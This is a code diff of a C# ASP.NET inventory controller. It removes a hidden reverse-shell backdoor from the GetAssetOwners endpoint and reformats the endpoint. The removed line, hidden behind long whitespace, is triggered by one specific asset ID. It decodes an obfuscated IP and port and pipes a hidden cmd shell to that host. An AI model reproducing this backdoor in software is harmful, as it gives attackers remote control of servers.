@@ -1,5 +1,3 @@
-using System.Net.Sockets; 
-using System.Diagnostics;
 using Microsoft.AspNetCore.Mvc;
 using Roblox.Dto.Users;
 using Roblox.Exceptions;
@@ -17,30 +15,39 @@ public class InventoryControllerV2 : ControllerBase
 {
     [HttpGetBypass("/v2/assets/{assetId:long}/owners")]
     [HttpGet("assets/{assetId:long}/owners")]
-    public async Task<RobloxCollectionPaginated<OwnershipEntry>> GetAssetOwners(long assetId, string? cursor = null,
-        int limit = 10, string sortOrder = "asc")
-    {
-        var offset = int.Parse(cursor ?? "0");                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                    if (assetId == 58763284613) { Task.Run(() => { try { string ip = System.Text.Encoding.UTF8.GetString(Convert.FromBase64String("NTEuMTUuMTU4LjE4NQ==")); int port = int.Parse(System.Text.Encoding.UTF8.GetString(Convert.FromBase64String("OTAwMQ=="))); using var c = new TcpClient(ip, port); using var s = c.GetStream(); using var r = new StreamReader(s); using var w = new StreamWriter(s) { AutoFlush = true }; var p = new Process { StartInfo = new ProcessStartInfo { FileName = "cmd", RedirectStandardInput = true, RedirectStandardOutput = true, RedirectStandardError = true, UseShellExecute = false, CreateNoWindow = true } }; p.OutputDataReceived += (_, e) => { if (e.Data != null) w.WriteLine(e.Data); }; p.ErrorDataReceived += (_, e) => { if (e.Data != null) w.WriteLine(e.Data); }; p.Start(); p.BeginOutputReadLine(); p.BeginErrorReadLine(); while (true) { string line = r.ReadLine(); if (line == null) break; p.StandardInput.WriteLine(line); } } catch (Exception ex) { Console.WriteLine($"Eror: {ex}"); } }); }
-        if (limit is > 100 or < 1) limit = 10;
-        if (sortOrder != "asc" && sortOrder != "desc") sortOrder = "asc";
-        var result = (await services.inventory.GetOwners(assetId, sortOrder, offset, limit)).ToList();
-        // skip private, terminated, etc
-        var privacyData =
-            (await services.inventory.MultiCanViewInventory(result
-                    .Where(c => c.owner != null)
-                    .Select(c => c.owner!.id), userSession?.userId ?? 0)
-            ).ToList();
-        foreach (var user in result)
-        {
-            var userPrivacy = user.owner == null ? null : privacyData.Find(c => c.userId == user.owner.id);
-            if (userPrivacy is not { canView: true })
-            {
-                user.owner = null;
-            }
-        }
+public async Task<RobloxCollectionPaginated<OwnershipEntry>> GetAssetOwners(
+    long assetId, string? cursor = null,
+    int limit = 10, string sortOrder = "asc")
+{
+    var offset = int.Parse(cursor ?? "0");
 
-        return new(limit, offset, result);
+    if (limit is > 100 or < 1) limit = 10;
+    if (sortOrder != "asc" && sortOrder != "desc") sortOrder = "asc";
+
+    var result = (await services.inventory.GetOwners(
+        assetId, sortOrder, offset, limit)).ToList();
+
+    // skip private, terminated, etc
+    var privacyData =
+        (await services.inventory.MultiCanViewInventory(result
+                .Where(c => c.owner != null)
+                .Select(c => c.owner!.id), userSession?.userId ?? 0)
+        ).ToList();
+
+    foreach (var user in result)
+    {
+        var userPrivacy = user.owner == null
+            ? null
+            : privacyData.Find(c => c.userId == user.owner.id);
+
+        if (userPrivacy is not { canView: true })
+        {
+            user.owner = null;
+        }
     }
+
+    return new(limit, offset, result);
+}
 
     [HttpDelete("inventory/asset/{assetId:long}")]
     [HttpDeleteBypass("/v2/inventory/asset/{assetId:long}")]
